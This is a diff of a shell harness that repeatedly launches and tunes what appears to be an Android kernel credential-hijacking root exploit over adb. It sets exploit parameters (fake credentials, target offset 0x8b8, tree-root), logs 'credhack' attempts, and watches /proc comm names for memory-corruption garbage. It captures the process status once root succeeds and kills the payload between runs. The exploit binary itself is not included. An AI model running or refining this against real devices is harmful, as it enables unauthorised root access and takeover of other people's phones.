@@ -7,7 +7,7 @@ MINUP=${MINUP:-70}   # ★A611b: 三星经验——开机 <120s 时写窗口关�
 BIN=tmp/root/bin/glf.p144; EXP=a38494be1b1a22eabd3e704dd3ea31d8
 LOG=tmp/root/credhack_attempts.log
 BASE="$(grep -oP 'ENVS="\K[^"]+' tmp/root/stage7.sh | tr ' ' '\n' | grep -vE '^G12_(T2_DELAY|CREDHIJACK|OWNER_TASK|LM_WAITER)' | tr '\n' ' ')"
-E="$BASE G12_T2_DELAY=500 G12_FAKE_CRED_LOW=1 G12_TGT_REL=0x8b8 G12_LM_FAKE2=1 G12_TREE_ROOT=1 G12_COMM_SELF_CHECK=1 G12_TASK_FROM_CUR=1 G12_MMAP_EV=1"
+E="$BASE G12_T2_DELAY=500 G12_FAKE_CRED_LOW=1 G12_TGT_REL=0x8b8 G12_LM_FAKE2=1 G12_TREE_ROOT=1 G12_TASK_FROM_CUR=1 G12_MMAP_EV=1"
 wait_dev() { local i U; for i in $(seq 1 60); do adb connect $DEV >/dev/null 2>&1
   U=$(timeout 6 adb -s $DEV shell 'cut -d. -f1 /proc/uptime' 2>/dev/null|tr -d '\r')
   [ -n "$U" ] && [ "$U" -gt ${MINUP:-130} ] 2>/dev/null && { echo "up=$U"; return 0; }; sleep 15; done; return 1; }
@@ -32,7 +32,9 @@ for A in $(seq 1 $MAX); do
 
   # ★A646: 空 comm 也必须报（WRITE_VAL=0 落地后 comm 首字节归零 ⇒ 读出来是空）。
   # 用 cmdline 非空过滤掉"正在退出的进程"这类噪声。
-  BAD=$(timeout 30 adb -s $DEV shell 'for f in /proc/[0-9]*/comm /proc/[0-9]*/task/[0-9]*/comm; do [ -f "$f" ] || continue; c=$(cat "$f" 2>/dev/null); case "$c" in ""|*zzzz*|*[![:print:]]*) echo "$f:[$c]";; esac; done' 2>/dev/null|tr -d '\r'|grep -av "^/proc/[0-9]*/comm:\[\]$"|head -4)
+  # ★A660: 二进制不能走 shell 变量（会被 adb/od/sh 处理坏）——直接按十六进制字节判
+  # ★A661: 逐字节判非可打印（旧版只看首字节 ⇒ 指针字节首字节常是可打印的 0x60，永远漏判）
+  BAD=$(timeout 35 adb -s $DEV shell 'for f in /proc/[0-9]*/comm /proc/[0-9]*/task/[0-9]*/comm; do [ -f "$f" ] || continue; for b in $(od -An -tx1 -N8 "$f" 2>/dev/null); do case "$b" in 0a) continue;; 0[0-9a-f]|1[0-9a-f]|7f|8[0-9a-f]|9[0-9a-f]|a[0-9a-f]|b[0-9a-f]|c[0-9a-f]|d[0-9a-f]|e[0-9a-f]|f[0-9a-f]) echo "NONPRINT $f byte=$b"; break;; esac; done; done' 2>/dev/null|tr -d '\r'|head -4)
   [ -n "$BAD" ] && echo "★★★ GARBAGE-COMM: $BAD" | tee -a $LOG
   [ "$HIT" = "1" ] && { timeout 20 adb -s $DEV shell 'cat /proc/$(pidof glfZ)/status 2>/dev/null|head -8' > tmp/root/HIT_credhack.txt 2>&1; exit 0; }
   timeout 10 adb -s $DEV shell 'killall -9 glfZ 2>/dev/null' >/dev/null 2>&1
